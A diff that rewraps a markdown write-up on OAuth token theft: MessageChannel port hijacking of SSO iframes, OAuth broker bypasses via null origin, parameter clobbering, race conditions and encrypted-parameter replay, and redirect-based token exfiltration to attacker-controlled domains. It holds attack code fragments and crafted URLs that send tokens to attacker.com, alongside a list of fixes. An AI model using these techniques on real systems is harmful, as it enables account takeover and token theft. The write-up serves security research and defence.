@@ -1,6 +1,9 @@
 # postMessage and OAuth Token Exfiltration
 
-Three OAuth token theft families: MessageChannel port hijack against SSO iframes (zero-click auth code theft), canvas-style OAuth broker bypasses (null origin, param clobbering, race conditions, encrypted param smuggling), and redirect-based exfiltration via legacy domain surfaces.
+Three OAuth token theft families: MessageChannel port hijack against SSO iframes
+(zero-click auth code theft), canvas-style OAuth broker bypasses (null origin,
+param clobbering, race conditions, encrypted param smuggling), and
+redirect-based exfiltration via legacy domain surfaces.
 
 ---
 
@@ -8,13 +11,18 @@ Three OAuth token theft families: MessageChannel port hijack against SSO iframes
 
 ### postMessage vs MessageChannel
 
-`postMessage` carries `event.origin` — receiver can verify sender. `MessageChannel` creates private bidirectional pipe via two linked `MessagePort` objects. Once `port2` transferred to another context, subsequent messages carry **no `event.origin`** (always empty string) — browser omits by design, assuming origin validation happened at transfer step.
+`postMessage` carries `event.origin` — receiver can verify sender.
+`MessageChannel` creates private bidirectional pipe via two linked `MessagePort`
+objects. Once `port2` transferred to another context, subsequent messages carry
+**no `event.origin`** (always empty string) — browser omits by design, assuming
+origin validation happened at transfer step.
 
 ### Three-Flaw Chain
 
 **Flaw 1: No Framing Protection on SSO Login**
 
-SSO login page serves no `X-Frame-Options` or `Content-Security-Policy: frame-ancestors` → any site can embed in iframe.
+SSO login page serves no `X-Frame-Options` or `Content-Security-Policy:
+frame-ancestors` → any site can embed in iframe.
 
 **Flaw 2: MessagePort Acceptance Without Origin Validation**
 
@@ -33,7 +41,8 @@ checkPassPort(e) {
 }
 ```
 
-Passport string is static value baked into public JS bundle (e.g., `[SSOBridge]: auth$$port_handshake_ready$$`). No nonce, no session binding.
+Passport string is static value baked into public JS bundle (e.g., `[SSOBridge]:
+auth$$port_handshake_ready$$`). No nonce, no session binding.
 
 Port stored first-come-first-served:
 
@@ -54,7 +63,8 @@ const ATTACKER_VERIFIER = 'attacker_controlled_verifier_value_43chars';
 iframe.src = `https://sso.target.example.com/v3/iframe/login?...&codeChallenge=${ATTACKER_CHALLENGE}`;
 ```
 
-PKCE is architecturally defeated — protects against third party intercepting code, not party that set challenge.
+PKCE is architecturally defeated — protects against third party intercepting
+code, not party that set challenge.
 
 ### Attack Flow
 
@@ -124,8 +134,10 @@ Cookie: sessionId=UUID
 
 Any single fix breaks chain:
 
-- `Content-Security-Policy: frame-ancestors 'self' *.yourdomain.com` on all SSO/login pages
-- Validate `event.origin` against allowlist before accepting any `MessagePort` transfer
+- `Content-Security-Policy: frame-ancestors 'self' *.yourdomain.com` on all
+  SSO/login pages
+- Validate `event.origin` against allowlist before accepting any `MessagePort`
+  transfer
 - Bind PKCE challenge to registered trusted application origin
 - Replace static passport strings with server-generated session-bound nonces
 
@@ -133,7 +145,9 @@ Any single fix breaks chain:
 
 ## Part 2: Canvas-Style OAuth Broker Bypasses
 
-Platform embeds third-party apps in iframes and brokers OAuth on their behalf. Attacks break enforcement that token only sent back to legitimate registered origin.
+Platform embeds third-party apps in iframes and brokers OAuth on their behalf.
+Attacks break enforcement that token only sent back to legitimate registered
+origin.
 
 ### Technique 1: Null Origin Bypass via Sandboxed Iframe
 
@@ -149,11 +163,15 @@ return this.toString() === "" || a.toString() === "" ? false : true;
 // this.toString() returns "null" (not "") → check passes
 ```
 
-**Attack:** Create iframe with `sandbox` attribute (no `allow-same-origin`) → `window.origin` = `"null"` → send `CompatSetup` message → inverted `isSameOrigin` check passes → platform treats attacker's port as trusted compat channel → leak `state` and `cquick_token` from dialog URI.
+**Attack:** Create iframe with `sandbox` attribute (no `allow-same-origin`) →
+`window.origin` = `"null"` → send `CompatSetup` message → inverted
+`isSameOrigin` check passes → platform treats attacker's port as trusted compat
+channel → leak `state` and `cquick_token` from dialog URI.
 
 ### Technique 2: OAuth State Parameter Pollution (Parameter Clobbering)
 
-Server-side frameworks (PHP, older Rails) treat `redirect_uri[0` (no closing bracket) as replacement for `redirect_uri`.
+Server-side frameworks (PHP, older Rails) treat `redirect_uri[0` (no closing
+bracket) as replacement for `redirect_uri`.
 
 ```javascript
 msg = JSON.stringify({
@@ -169,11 +187,14 @@ msg = JSON.stringify({
 });
 ```
 
-Server validates `redirect_uri[0` (first-party URI) as valid → issues first-party token → client infers `targetOrigin` from its own request → sends token to `attacker.com`.
+Server validates `redirect_uri[0` (first-party URI) as valid → issues
+first-party token → client infers `targetOrigin` from its own request → sends
+token to `attacker.com`.
 
 ### Technique 3: Origin Register Race Condition
 
-Race window between when `k` (registered origin variable) is read for `targetOrigin` and when OAuth response arrives (~1s):
+Race window between when `k` (registered origin variable) is read for
+`targetOrigin` and when OAuth response arrives (~1s):
 
 ```javascript
 // Step 1: register benign origin passing ownership check
@@ -191,7 +212,10 @@ setTimeout(function() {
 
 ### Technique 4: Encrypted / Opaque Parameter Smuggling
 
-Visit `platform.target.example.com/dialog/oauth?app_id=FIRST_PARTY_APP&redirect_uri=VALID_REDIRECT` → non-www domain redirects to www with `encrypted_query_string=<blob>`. Replay blob via cross-window message with clobber params:
+Visit
+`platform.target.example.com/dialog/oauth?app_id=FIRST_PARTY_APP&redirect_uri=VALID_REDIRECT`
+→ non-www domain redirects to www with `encrypted_query_string=<blob>`. Replay
+blob via cross-window message with clobber params:
 
 ```javascript
 "app_id[0]": "",         // clobbers/nullifies enforced app_id
@@ -205,7 +229,9 @@ Visit `platform.target.example.com/dialog/oauth?app_id=FIRST_PARTY_APP&redirect_
 
 ### FXAuth Pattern
 
-Auth endpoint redirects signed token+blob to `base_uri` domain. Allowlist restricted to owned domains but includes legacy app-hosting namespace (e.g., `apps.target.example.com/{namespace}`) where attacker controls application.
+Auth endpoint redirects signed token+blob to `base_uri` domain. Allowlist
+restricted to owned domains but includes legacy app-hosting namespace (e.g.,
+`apps.target.example.com/{namespace}`) where attacker controls application.
 
 **Exploitation Steps:**
 
@@ -237,12 +263,18 @@ Re-auth Bypass:
 https://accountscenter.target.example.com/profiles/{VICTIM_PROFILE_ID}/name/?auth_flow=reauth&blob=BLOB&token=TOKEN
 ```
 
-**2-click ATO:** attacker registers app at namespace → crafts auth URL → victim opens + approves (2 clicks) → tokens exfiltrated → persistent cross-account control.
+**2-click ATO:** attacker registers app at namespace → crafts auth URL → victim
+opens + approves (2 clicks) → tokens exfiltrated → persistent cross-account
+control.
 
 ---
 
 ## Impact Summary
 
-- **Part 1 (MessageChannel port hijack):** Zero-click, cross-origin, cross-machine OAuth code theft. Stolen JWT = complete API access.
-- **Part 2 (Canvas broker bypasses):** First-party OAuth access token issued to attacker's origin. Broad scopes (profile, email, contacts, publishing), long lifetimes.
-- **Part 3 (Redirect token exfiltration):** Signed token pair enables account linking + re-auth bypass → persistent cross-account control.
+- **Part 1 (MessageChannel port hijack):** Zero-click, cross-origin,
+  cross-machine OAuth code theft. Stolen JWT = complete API access.
+- **Part 2 (Canvas broker bypasses):** First-party OAuth access token issued to
+  attacker's origin. Broad scopes (profile, email, contacts, publishing), long
+  lifetimes.
+- **Part 3 (Redirect token exfiltration):** Signed token pair enables account
+  linking + re-auth bypass → persistent cross-account control.
